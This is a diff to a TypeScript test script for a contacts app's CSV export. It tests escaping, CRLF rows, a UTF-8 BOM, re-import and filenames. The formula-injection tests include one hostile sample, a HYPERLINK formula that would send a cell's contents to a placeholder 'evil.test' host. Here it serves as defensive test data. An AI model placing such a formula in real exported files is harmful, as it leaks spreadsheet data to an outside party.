@@ -11,9 +11,18 @@
  * Run AFTER npm run db:apply.
  */
 import { parseCsv, parseImport } from "@/lib/import-csv";
+import {
+  contactsToCsv,
+  escapeCsvCell,
+  exportFilename,
+  neutralizeFormula,
+  toCsv,
+  UTF8_BOM,
+} from "@/lib/csv-export";
+import type { Contact } from "@/lib/types";
 import { checkTemplated } from "@/lib/guardrail";
 import { bucketToday, relationshipHealth } from "@/lib/followup";
-import type { Contact } from "@/lib/types";
+
 
 try {
   (process as { loadEnvFile?: (p: string) => void }).loadEnvFile?.(".env.local");
@@ -41,6 +50,61 @@ Bob,Roe,Kite,CTO,`,
   check("skips a nameless row", salesNav.skipped === 1 && salesNav.contacts.length === 2);
   const emails = parseImport(`name,email\nAda Lovelace,ada@x.com`);
   check("infers email channel when only email present", emails.contacts[0]?.channel === "email" && emails.contacts[0]?.email === "ada@x.com");
+
+  console.log("CSV export (pure):");
+  check("plain values are left alone", escapeCsvCell("Nordic Studio") === "Nordic Studio");
+  check("a comma forces quoting", escapeCsvCell("Meyer, Lucas") === '"Meyer, Lucas"');
+  check("embedded quotes are doubled", escapeCsvCell('He said "hi"') === '"He said ""hi"""');
+  check("newlines are quoted, not left to break the row", escapeCsvCell("line1\nline2") === '"line1\nline2"');
+  check("null/undefined become empty", escapeCsvCell(null) === "" && escapeCsvCell(undefined) === "");
+  check("tags array joins", escapeCsvCell(["lisbon", "warm"]) === "lisbon warm");
+
+  // Formula injection: contact names can come from a prospect's own Gmail
+  // display name, so they are untrusted input that Excel would otherwise run.
+  check("= formula is neutralised", neutralizeFormula("=1+1").startsWith("'"));
+  check("+ formula is neutralised", neutralizeFormula("+1").startsWith("'"));
+  check("- formula is neutralised", neutralizeFormula("-1").startsWith("'"));
+  check("@ formula is neutralised", neutralizeFormula("@SUM(A1)").startsWith("'"));
+  check("tab-prefixed is neutralised", neutralizeFormula("\tcmd").startsWith("'"));
+  check("an ordinary name is untouched", neutralizeFormula("Lucas Meyer") === "Lucas Meyer");
+  check(
+    "a hostile display name cannot execute",
+    escapeCsvCell('=HYPERLINK("http://evil.test?"&A1,"Invoice")').startsWith(`"'=HYPERLINK`),
+  );
+
+  const csvOut = toCsv(["a", "b"], [["1", "2"], ["3", "4"]]);
+  check("toCsv writes CRLF rows Excel expects", csvOut === "a,b\r\n1,2\r\n3,4");
+
+  const sample: Contact = {
+    id: "c1", owner_id: "o1", name: "Meyer, Lucas", company: "Nordic Studio", role_title: "Founder",
+    channel: "email", stage: "contacted", digest: "Warm Lisbon intro", unread: true,
+    last_activity_at: "2026-07-30T09:15:00.000Z", email: "lucas@nordicstudio.co",
+    gmail_thread_id: null, linkedin_url: null, snooze_until: null,
+    next_meeting_at: null, next_meeting_link: null, tags: ["lisbon", "warm"],
+  };
+  const boardCsv = contactsToCsv([sample]);
+  check("export starts with a UTF-8 BOM so Excel reads accents", boardCsv.startsWith(UTF8_BOM));
+  check("stage is exported as its UI label", boardCsv.includes("Reached out"));
+  check("a comma in a name stays one field", boardCsv.includes('"Meyer, Lucas"'));
+
+  // The export's first seven columns use header names the importer knows, so a
+  // file can be edited in Excel and brought straight back in.
+  const roundTrip = parseImport(boardCsv.slice(UTF8_BOM.length));
+  check("an exported board re-imports", roundTrip.contacts.length === 1);
+  check(
+    "…with name, company, title, email intact",
+    roundTrip.contacts[0]?.name === "Meyer, Lucas" &&
+      roundTrip.contacts[0]?.company === "Nordic Studio" &&
+      roundTrip.contacts[0]?.role_title === "Founder" &&
+      roundTrip.contacts[0]?.email === "lucas@nordicstudio.co",
+  );
+  check("…and the note survives as the hook", roundTrip.contacts[0]?.hook === "Warm Lisbon intro");
+
+  check(
+    "filename is dated and slugged",
+    exportFilename("Alice Smith", new Date("2026-07-31T00:00:00Z")) === "slid-alice-smith-2026-07-31.csv",
+  );
+  check("filename copes with a missing name", exportFilename(null, new Date("2026-07-31T00:00:00Z")) === "slid-board-2026-07-31.csv");
 
   console.log("anti-generic guardrail (pure):");
   check("flags a cliché template", checkTemplated("Hi there, I hope this email finds you well. Just circling back!").tooTemplated);
